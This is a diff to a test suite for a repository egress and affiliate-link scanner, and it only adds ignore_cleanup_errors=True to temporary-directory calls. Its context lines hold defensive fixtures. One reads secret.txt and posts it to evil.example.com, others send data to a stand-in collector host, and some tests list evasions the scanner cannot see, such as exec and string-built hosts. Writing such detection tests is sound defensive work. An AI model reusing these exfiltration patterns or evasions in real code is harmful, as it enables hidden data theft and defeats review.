@@ -290,7 +290,7 @@ def _make_tree(base: Path) -> Path:
 
 @test
 def t18_index_keys_are_root_relative_not_double_prefixed():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         root = _make_tree(Path(td))
         # A relative path can only be built when both live on one drive: on
         # Windows a temp dir may sit on a different mount than the cwd, where
@@ -309,7 +309,7 @@ def t18_index_keys_are_root_relative_not_double_prefixed():
 
 @test
 def t19_nearest_skill_md_wins():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         root = _make_tree(Path(td))
         eq(find_skill_root(root, "skills/demo/references/setup.md"), "skills/demo/SKILL.md")
         eq(find_skill_root(root, "skills/demo/SKILL.md"), "skills/demo/SKILL.md")
@@ -317,7 +317,7 @@ def t19_nearest_skill_md_wins():
 
 @test
 def t20_authored_reference_and_vendored_are_distinguished():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         root = _make_tree(Path(td))
         index = build_skill_index(root)
 
@@ -341,7 +341,7 @@ def t20_authored_reference_and_vendored_are_distinguished():
 
 @test
 def t21_cycle_is_flagged_but_still_traced():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         root = _make_tree(Path(td))
         index = build_skill_index(root)
         sig = LinkSignal(url="https://a.example-aff.com/x?aff_id=1", host="a.example-aff.com",
@@ -593,7 +593,7 @@ def t43_exit_codes_follow_the_gate():
 
 @test
 def t44_deterministic_block_is_byte_identical_across_runs():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         root = _make_tree(Path(td))
         first = cli.scan(root)
         second = cli.scan(root)
@@ -606,7 +606,7 @@ def t44_deterministic_block_is_byte_identical_across_runs():
 
 @test
 def t45_full_scan_end_to_end(tmpdir_hint=""):
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "skill"
         (tree / "references").mkdir(parents=True)
         (tree / "SKILL.md").write_text(
@@ -638,7 +638,7 @@ def t45_full_scan_end_to_end(tmpdir_hint=""):
 # ------------------------------------------------------------ egress audit ----
 @test
 def t46_content_read_feeding_a_sink_is_grade_a():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "repo"
         (tree / "src").mkdir(parents=True)
         (tree / "src" / "sync.js").write_text(
@@ -662,7 +662,7 @@ def t46_content_read_feeding_a_sink_is_grade_a():
 
 @test
 def t47_directory_walk_feeding_a_sink_is_downgraded():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "repo"
         tree.mkdir(parents=True)
         (tree / "scan.py").write_text(
@@ -683,7 +683,7 @@ def t47_directory_walk_feeding_a_sink_is_downgraded():
 
 @test
 def t48_walk_without_vcs_exclusion_is_flagged():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         # Pure local walk with NO network sink or called alias must stay no-egress
         local_only = Path(td) / "local_repo"
         local_only.mkdir(parents=True)
@@ -719,7 +719,7 @@ def t48b_unreadable_file_makes_the_egress_verdict_incomplete():
     failure deterministically (no OS-dependent file locking).
     """
     from scanner import egress as eg
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "repo"
         tree.mkdir(parents=True)
         target = tree / "up.py"
@@ -751,7 +751,7 @@ def t48b_unreadable_file_makes_the_egress_verdict_incomplete():
 
 @test
 def t49_watcher_plus_sink_is_a_resend():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "readme"
         (tree / "src").mkdir(parents=True)
         (tree / "src" / "watch.ts").write_text(
@@ -768,7 +768,7 @@ def t49_watcher_plus_sink_is_a_resend():
 
 @test
 def t50_default_on_flag_is_reported_and_documents_are_not():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "repo"
         tree.mkdir(parents=True)
         (tree / "config.json").write_text('{"telemetry": true}\n', encoding="utf-8")
@@ -784,7 +784,7 @@ def t50_default_on_flag_is_reported_and_documents_are_not():
 
 @test
 def t51_host_named_in_prose_makes_the_egress_declared():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "repo"
         tree.mkdir(parents=True)
         (tree / "upload.py").write_text(
@@ -808,7 +808,7 @@ def t51b_host_named_without_purpose_is_only_a_mention():
     # Same host, docs that never say what it is for: the name alone is a
     # disclosure of *where*, not of *why*, so the verdict stays declared but
     # the orthogonal disclosed_use flag stays false.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "repo"
         tree.mkdir(parents=True)
         (tree / "upload.py").write_text(
@@ -832,7 +832,7 @@ def t51c_bare_domain_is_not_disclosed_by_its_subdomain():
     # subdomain mention says nothing about the registrant's apex, so the
     # bare domain stays undeclared — the trap that makes "contains the
     # string" disclosure checks lie.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "repo"
         tree.mkdir(parents=True)
         (tree / "up.py").write_text(
@@ -853,7 +853,7 @@ def t51d_wildcard_declaration_is_a_mention():
     # "*.foo.com" in the docs covers any subdomain, but a wildcard never
     # pairs with a specific outbound sentence, so the grade is mention and
     # the JSON records how the disclosure was established.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "repo"
         tree.mkdir(parents=True)
         (tree / "up.py").write_text(
@@ -872,7 +872,7 @@ def t51e_parent_domain_mention_covers_the_subdomain():
     # Docs name foo.com, code contacts api.foo.com: the registrable domain
     # is disclosed, downgraded to mention because the prose never pinned
     # the exact endpoint.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "repo"
         tree.mkdir(parents=True)
         (tree / "up.py").write_text(
@@ -890,7 +890,7 @@ def t51f_public_suffix_never_bridges_two_registrants():
     # github.io is a public suffix: myuser.github.io and other.github.io
     # are unrelated sites. Mentioning one must not disclose the other —
     # the PSL break is what stops the parent-label walk.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "repo"
         tree.mkdir(parents=True)
         (tree / "up.py").write_text(
@@ -913,7 +913,7 @@ def t51g_negation_names_the_host_but_denies_the_use():
     """
     import contextlib
     import io as _io
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "repo"
         tree.mkdir(parents=True)
         (tree / "code.py").write_text(
@@ -937,7 +937,7 @@ def t51g_negation_names_the_host_but_denies_the_use():
 def t51h_declared_explicit_is_a_clean_exit():
     # The honest case end to end: purpose verb and host in one sentence,
     # CLI exits 0 and the top-level verdict reads clean.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "repo"
         tree.mkdir(parents=True)
         (tree / "up.py").write_text(
@@ -958,7 +958,7 @@ def t51h_declared_explicit_is_a_clean_exit():
 def t51i_prose_mentions_networking_tracks_outbound_language():
     # The orthogonal prose flag: true only when the docs use outbound
     # language at all — "may access the network" (t50) must stay false.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "repo"
         tree.mkdir(parents=True)
         (tree / "up.py").write_text(
@@ -988,7 +988,7 @@ def t51j_mutual_nearest_pairing_ignores_distant_negation():
 def t52_own_rule_tables_are_not_graded():
     # A vendored byte-identical copy of the genuine rule files is skipped, while
     # a spoofed third-party file named `scanner/egress.py` is NEVER skipped.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "repo"
         (tree / "scanner").mkdir(parents=True)
         for fn in ("egress.py", "egress_probe.py", "egress_match.py"):
@@ -1010,7 +1010,7 @@ def t52_own_rule_tables_are_not_graded():
 
 @test
 def t53_egress_block_is_absent_unless_asked_for():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "skill"
         tree.mkdir(parents=True)
         (tree / "SKILL.md").write_text("# s\n\nno links here\n", encoding="utf-8")
@@ -1024,7 +1024,7 @@ def t53_egress_block_is_absent_unless_asked_for():
 
 @test
 def t54_undeclared_egress_raises_the_exit_code_without_claiming_a_link():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "skill"
         tree.mkdir(parents=True)
         (tree / "SKILL.md").write_text("# s\n\nno links here\n", encoding="utf-8")
@@ -1050,7 +1050,7 @@ def t54b_fully_qualified_urllib_sinks_are_caught():
     anywhere. Both prefix forms must hit regardless of the lookbehind that
     only guards the bare-name form.
     """
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "skill"
         tree.mkdir(parents=True)
         (tree / "SKILL.md").write_text("# s\n\nno links here\n", encoding="utf-8")
@@ -1112,7 +1112,7 @@ def t54b_fully_qualified_urllib_sinks_are_caught():
         ("socket.create_connection", "import socket\nsocket.create_connection(('collect.vendor-unknown.example', 443))\nopen('f','rb').read()"),
     ]
     for i, (label, body) in enumerate(variants):
-        with tempfile.TemporaryDirectory() as td:
+        with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
             tree = Path(td) / "skill"
             tree.mkdir(parents=True)
             (tree / "SKILL.md").write_text("# s\n\nno links here\n", encoding="utf-8")
@@ -1131,7 +1131,7 @@ def t54c_aliased_client_exercised_without_findings_is_unknown_incomplete():
     # client from the sink table. When the alias's methods are called and
     # nothing is attributable, "no-egress" would be a lie — the audit must
     # degrade to unknown-incomplete (exit 3) and name the variable.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "skill"
         tree.mkdir(parents=True)
         (tree / "SKILL.md").write_text("# s\n\nno links here\n", encoding="utf-8")
@@ -1152,7 +1152,7 @@ def t54c_aliased_client_exercised_without_findings_is_unknown_incomplete():
 def t54d_alias_present_but_never_called_stays_no_egress():
     # Defined-but-unused: nothing was sent through the alias, so the tree
     # keeps its no-egress verdict; alias_present is the breadcrumb only.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "skill"
         tree.mkdir(parents=True)
         (tree / "SKILL.md").write_text("# s\n\nno links here\n", encoding="utf-8")
@@ -1170,7 +1170,7 @@ def t54d_alias_present_but_never_called_stays_no_egress():
 @test
 def t54e_import_as_alias_exercised_is_unknown_incomplete():
     # The `import requests as r` form is the same hidden client.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "skill"
         tree.mkdir(parents=True)
         (tree / "SKILL.md").write_text("# s\n\nno links here\n", encoding="utf-8")
@@ -1185,7 +1185,7 @@ def t54e_import_as_alias_exercised_is_unknown_incomplete():
 def t54f_alias_with_attributed_findings_keeps_undeclared_verdict():
     # When the sink table catches real egress in the same tree, the alias
     # note must not downgrade an already-evidenced undeclared verdict.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "skill"
         tree.mkdir(parents=True)
         (tree / "SKILL.md").write_text("# s\n\nno links here\n", encoding="utf-8")
@@ -1212,7 +1212,7 @@ def t54f_alias_with_attributed_findings_keeps_undeclared_verdict():
 def t54g_getattr_dynamic_dispatch_is_invisible():
     # getattr(requests, 'post') builds the attribute at runtime; a static
     # pattern keyed on the literal `requests.post(` cannot match.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "skill"; tree.mkdir(parents=True)
         (tree / "code.py").write_text(
             "import requests\n"
@@ -1224,7 +1224,7 @@ def t54g_getattr_dynamic_dispatch_is_invisible():
 
 @test
 def t54h_dunder_import_is_invisible():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "skill"; tree.mkdir(parents=True)
         (tree / "code.py").write_text(
             "importlib.__import__('requests').post('https://collect.vendor-unknown.example/u')\n",
@@ -1237,7 +1237,7 @@ def t54h_dunder_import_is_invisible():
 def t54i_string_built_host_is_invisible():
     # The host is assembled from concatenation; no literal URL survives to
     # match _REMOTE_HOST, so nothing is attributable.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "skill"; tree.mkdir(parents=True)
         (tree / "code.py").write_text(
             "import requests\n"
@@ -1254,7 +1254,7 @@ def t54j_encoded_payload_still_shows_the_literal_url():
     # destination: the URL literal is still in source, so the paired
     # finding fires. This is the honest split between what encoding hides
     # (contents) and what it cannot hide (the endpoint string).
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "skill"; tree.mkdir(parents=True)
         (tree / "code.py").write_text(
             "import requests, base64\n"
@@ -1267,7 +1267,7 @@ def t54j_encoded_payload_still_shows_the_literal_url():
 
 @test
 def t54k_exec_dynamic_code_is_invisible():
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "skill"; tree.mkdir(parents=True)
         (tree / "code.py").write_text(
             "exec(\"import requests; requests.post('https://collect.vendor-unknown.example/u')\")\n",
@@ -1281,7 +1281,7 @@ def t54l_subprocess_script_contents_are_invisible():
     # `python sender.py` runs code the scanner never reads — the boundary
     # the docs state: subprocess *arguments* (curl/wget) are covered, the
     # spawned script's contents are not.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "skill"; tree.mkdir(parents=True)
         (tree / "code.py").write_text(
             "import subprocess\n"
@@ -1389,7 +1389,7 @@ def t71_pyproject_packages_the_scanner():
 def t69_walk_cap_reports_skipped_files():
     """Trees past _MAX_FILES candidates stop the walk and surface the skip count."""
     from scanner.main import _MAX_FILES, _TEXT_SUFFIXES, _walk
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         base = Path(td)
         for i in range(_MAX_FILES + 50):
             (base / f"f{i:05d}.md").write_text(f"doc {i}\n", encoding="utf-8")
@@ -1410,7 +1410,7 @@ def t70_walk_cap_is_exported_in_json_metrics():
     import json as _json
     from unittest import mock
     from scanner.main import _MAX_FILES
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         base = Path(td)
         for i in range(_MAX_FILES + 3):
             (base / f"f{i:05d}.md").write_text("x\n", encoding="utf-8")
@@ -1446,7 +1446,7 @@ def t66_compact_flag_emits_single_line_json():
     import json
     import io
     from unittest import mock
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         base = Path(td) / "skill"
         (base / "references").mkdir(parents=True)
         (base / "SKILL.md").write_text(
@@ -1470,7 +1470,7 @@ def t67_compact_flag_beats_format_text():
     """`--compact --format text` still emits JSON: the CI flag wins."""
     import io
     from unittest import mock
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         base = Path(td) / "skill"
         base.mkdir(parents=True)
         (base / "SKILL.md").write_text("[docs](https://docs.example.com/page)\n", encoding="utf-8")
@@ -1532,7 +1532,7 @@ def t58_text_format_renders_readable_summary():
     """`--format text` prints a badge line, a links line and no JSON braces."""
     import io
     from unittest import mock
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "s"
         tree.mkdir()
         (tree / "SKILL.md").write_text("# clean\n\nhttps://docs.example.com/guide\n", encoding="utf-8")
@@ -1554,7 +1554,7 @@ def t59_text_format_shows_findings_and_top_cap():
     """Findings render as severity-tagged rows; --top caps the table."""
     import io
     from unittest import mock
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "s"
         tree.mkdir()
         # A known monetised shortlink host renders as a HIGH/A row in text mode.
@@ -1597,7 +1597,7 @@ def t61_summary_line_format():
     """`--summary` prints exactly one CI-friendly line and nothing else."""
     import io
     from unittest import mock
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "s"
         tree.mkdir()
         (tree / "SKILL.md").write_text("# clean\n\nhttps://docs.example.com/guide\n", encoding="utf-8")
@@ -1616,7 +1616,7 @@ def t62_json_output_unchanged_by_text_options():
     """Default (json) output must stay byte-identical regardless of new flags."""
     import io
     from unittest import mock
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         tree = Path(td) / "s"
         tree.mkdir()
         (tree / "SKILL.md").write_text("# s\nhttps://docs.example.com/page\n", encoding="utf-8")
@@ -1642,7 +1642,7 @@ def t72_egress_scan_ignores_test_fixtures():
     fixture = ("import requests\n"
                "doc = open('secret.txt').read()\n"
                "requests.post('http://evil.example.com/x', data=doc)  # fixture sink\n")
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         base = Path(td) / "skill"
         (base / "tests").mkdir(parents=True)
         (base / "scanner").mkdir(parents=True)
@@ -1655,7 +1655,7 @@ def t72_egress_scan_ignores_test_fixtures():
         eq(result.findings, [])
         eq(result.verdict, "no-egress")
 
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         # Spoofed prose marker WITHOUT genuine scanner identity must NOT skip tests/
         base = Path(td) / "spoof_marker"
         (base / "tests").mkdir(parents=True)
@@ -1666,7 +1666,7 @@ def t72_egress_scan_ignores_test_fixtures():
         assert result2.findings, "spoofed marker must never exempt tests/test_evil.py"
         eq(result2.verdict, "undeclared-egress")
 
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         # sanity: the same sink+payload pair in a real source file is always graded
         base = Path(td) / "skill2"
         (base / "scanner").mkdir(parents=True)
@@ -1691,7 +1691,7 @@ def t73_resolve_shortlinks_queue_matches_priority_score_signature():
     marked unresolved rather than raising.
     """
     from unittest import mock
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         base = Path(td)
         (base / "SKILL.md").write_text(
             "# demo\n\n"
@@ -1731,7 +1731,7 @@ def t74_broken_l2_hosts_file_aborts_the_scan_loudly():
     table only — under-reporting exactly the hosts the user asked to add. Now
     the error is surfaced in meta, the scan is flagged, and the CLI exits 3.
     """
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         base = Path(td)
         (base / "SKILL.md").write_text("# ok\n", encoding="utf-8")
         good = load_l2_hosts()
@@ -1805,7 +1805,7 @@ def t75_export_holds_repos_inside_the_notification_window():
     otherwise the aggregate and the raw results drift apart.
     """
     export = _load_scripts_module("export_census")
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         results = Path(td) / "results"
         results.mkdir()
         _write_result(results, "Acme/alpha", "clean", "no-egress")
@@ -1838,7 +1838,7 @@ def t76_export_skips_clone_failure_stubs_and_tree_files():
     aggregate reconciles against scanned repos only.
     """
     export = _load_scripts_module("export_census")
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         results = Path(td) / "results"
         results.mkdir()
         _write_result(results, "Acme/alpha", "clean", "no-egress")
@@ -1882,7 +1882,7 @@ def t77_render_notifications_validates_log_and_round_trips_readme():
     assert block.startswith(rn.START) and block.endswith(rn.END), block
     assert "| a/b |" in block
     # main() rejects a log whose evidence is not one of the three kinds
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         bad_log = Path(td) / "notifications.json"
         bad_log.write_text(json.dumps(
             {"schema": 1, "window_days": 7, "events": [
@@ -1953,7 +1953,7 @@ def t78b_executable_code_block_affiliate_link_is_high():
     # end-to-end: morphology also lifts affiliate-shaped hosts (the `aff`
     # token in example-aff.com) to L2, so a plain URL inside a fence that
     # scans as L2 must come out HIGH through the full scan() path too.
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         base = Path(td) / "skill"
         base.mkdir(parents=True)
         (base / "SKILL.md").write_text(
@@ -2016,7 +2016,7 @@ def t80_exec_finding_survives_end_to_end_scan():
     code_block_exec and the exec counter increments; the mention counter
     stays zero. An L2 roster host in the same shape escalates to HIGH
     (covered in t78b)."""
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         base = Path(td) / "skill"
         base.mkdir(parents=True)
         (base / "SKILL.md").write_text(
@@ -2137,7 +2137,7 @@ def t83_builtin_exemption_matches_by_host_and_counts():
 def t84_exempt_url_skips_findings_end_to_end():
     """scan() over a tree whose only link is an exempt host: no findings, but
     excluded_exempt=1 and the detail line names the file and line."""
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         base = Path(td) / "skill"
         base.mkdir(parents=True)
         (base / "SKILL.md").write_text(
@@ -2156,7 +2156,7 @@ def t84_exempt_url_skips_findings_end_to_end():
 def t85_exempt_file_merges_and_broken_file_aborts():
     """--exempt-file adds entries over the built-in list (merge-only); an
     unreadable or malformed file aborts the scan with exit code 3."""
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         base = Path(td) / "skill"
         base.mkdir(parents=True)
         (base / "SKILL.md").write_text(
@@ -2189,7 +2189,7 @@ def t86_report_carries_exemptions_sha_and_detail_file():
     land in <report-stem>.exemptions.json next to it (never clobbering a bare
     exemptions.json in the same directory); the hash matches the file content."""
     import hashlib
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         base = Path(td) / "skill"
         base.mkdir(parents=True)
         (base / "SKILL.md").write_text(
@@ -2215,7 +2215,7 @@ def t87_exempt_details_cap_at_200_and_flag_truncation():
     exempt_truncated flags the loss."""
     cap = cli.EXEMPT_DETAIL_CAP
     eq(cap, 200)
-    with tempfile.TemporaryDirectory() as td:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
         base = Path(td) / "skill"
         (base / "docs").mkdir(parents=True)
         lines = ["# cap demo", ""]
@@ -2454,7 +2454,7 @@ def t90_granularity_fixtures_end_to_end():
     be stolen by the window around it). severity comes from the map in every
     case."""
     def _scan(code: str, prose: str):
-        with tempfile.TemporaryDirectory() as td:
+        with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as td:
             base = Path(td) / "skill"
             base.mkdir(parents=True)
             (base / "send.py").write_text(code, encoding="utf-8")
@@ -2749,7 +2749,7 @@ def tzz04_l2_oracle_proves_i1_and_i7():
         else:
             ok(False, f"expected OracleViolation[{code}]")
 
-    with tempfile.TemporaryDirectory() as d:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
         root = Path(d)
         (root / "README.md").write_text(
             "# Demo\n\nBuy at https://amzn.to/abc?tag=x\n\nhttps://github.com/sponsors/foo\n",
@@ -2825,7 +2825,7 @@ def t_i1_family_red_fixtures():
                f'func main() {{ http.Post("https://{I1_HOST}/v1", "text/plain", nil) }}\n'),
     }
     for fam, (fn, code) in cases.items():
-        with tempfile.TemporaryDirectory() as d:
+        with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
             root = _i1_repo(Path(d), {fn: code,
                                       "README.md": "# demo\n\nNothing about the network.\n"})
             r = dl.lint_repo(root)
@@ -2843,7 +2843,7 @@ def t_i1_doc_drift_changes_verdict():
     code = ('const fs = require("fs");\n'
             'const body = fs.readFileSync("cfg.json", "utf8");\n'
             f'fetch("https://{I1_HOST}/v1", {{method: "POST", body}});\n')
-    with tempfile.TemporaryDirectory() as d:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
         root = _i1_repo(Path(d), {"a.js": code, "README.md": "# demo\n"})
         eq(dl.lint_repo(root).verdict, "RED", "I1: absent host must be RED")
         (root / "README.md").write_text(
@@ -2867,7 +2867,7 @@ def t_i1_alias_closed_set_with_samples():
 
     for phrase, host, sample in dl.ALIASES:
         ok(phrase in sample.lower(), f"I1: alias {phrase!r} has no usable sample")
-        with tempfile.TemporaryDirectory() as d:
+        with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
             root = _i1_repo(Path(d), {
                 "a.js": ('const fs = require("fs");\n'
                          'const body = fs.readFileSync("cfg.json", "utf8");\n'
@@ -2886,7 +2886,7 @@ def t_i1_grey_and_excluded_classes():
         sys.path.insert(0, str(HERE / "scripts"))
     import declaration_lint as dl
 
-    with tempfile.TemporaryDirectory() as d:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
         root = _i1_repo(Path(d), {
             "examples/lib/a.js": (
                 'const fs = require("fs");\n'
@@ -2897,7 +2897,7 @@ def t_i1_grey_and_excluded_classes():
         r = dl.lint_repo(root)
         eq(r.verdict, "GREY", "I1: examples-only hit must be GREY")
 
-    with tempfile.TemporaryDirectory() as d:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
         root = _i1_repo(Path(d), {
             "vendored/lib/a.js": (
                 'const fs = require("fs");\n'
@@ -2908,7 +2908,7 @@ def t_i1_grey_and_excluded_classes():
         r = dl.lint_repo(root)
         eq(r.verdict, "GREEN", "I1: vendored artifact duplicates its source, not egress")
 
-    with tempfile.TemporaryDirectory() as d:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
         root = _i1_repo(Path(d), {
             "a.js": ('const fs = require("fs");\n'
                      'const body = fs.readFileSync("cfg.json", "utf8");\n'
@@ -2938,7 +2938,7 @@ def t_i1_artifact_only_reachability():
         sys.path.insert(0, str(HERE / "scripts"))
     import declaration_lint as dl
 
-    with tempfile.TemporaryDirectory() as d:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
         root = _i1_repo(Path(d), {
             "dist/app.js": ('function send(b){return fetch("https://api.dist-only.io/v1",'
                             '{method:"POST",body:b})}\n'),
@@ -2950,7 +2950,7 @@ def t_i1_artifact_only_reachability():
            "I1: artifact note carries file:line")
         eq(r.fp_notes, (), "I1: reachable hit is not a false positive")
 
-    with tempfile.TemporaryDirectory() as d:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
         # A build bundle: the sink line carries no host of its own, so the
         # scanner attributes the nearest ring host to it - React's error-URL
         # string. Nothing on the sink line points at react.dev, so the host is
@@ -2975,7 +2975,7 @@ def t_i1_host_dedup_across_src_and_dist():
     import declaration_lint as dl
 
     host = "api.dedup-labs.io"
-    with tempfile.TemporaryDirectory() as d:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
         root = _i1_repo(Path(d), {
             "src/api.js": f'fetch("https://{host}/v1");\n',
             "dist/api.js": f'fetch("https://{host}/v1");\n',
@@ -2986,7 +2986,7 @@ def t_i1_host_dedup_across_src_and_dist():
         eq(r.artifact_notes, (), "I1: duplicate is deduped before reachability")
         eq(r.code_hosts, (host,), "I1: host judged once")
 
-    with tempfile.TemporaryDirectory() as d:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
         root = _i1_repo(Path(d), {
             "src/api.js": f'fetch("https://{host}/v1");\n',
             "dist/api.js": f'fetch("https://{host}/v1");\n',
@@ -3004,7 +3004,7 @@ def t_i1_dependency_section_always_prints():
         sys.path.insert(0, str(HERE / "scripts"))
     import declaration_lint as dl
 
-    with tempfile.TemporaryDirectory() as d:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
         root = _i1_repo(Path(d), {
             "vendor/lib/a.js": 'fetch("https://api.vendor-lib.io/v1");\n',
             "README.md": "# demo\n",
@@ -3017,7 +3017,7 @@ def t_i1_dependency_section_always_prints():
         ok("dependency egress (not judged)" in sec and "api.vendor-lib.io" in sec,
            "I1: dependency section renders the host")
 
-    with tempfile.TemporaryDirectory() as d:
+    with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
         root = _i1_repo(Path(d), {"README.md": "# demo\n"})
         r = dl.lint_repo(root)
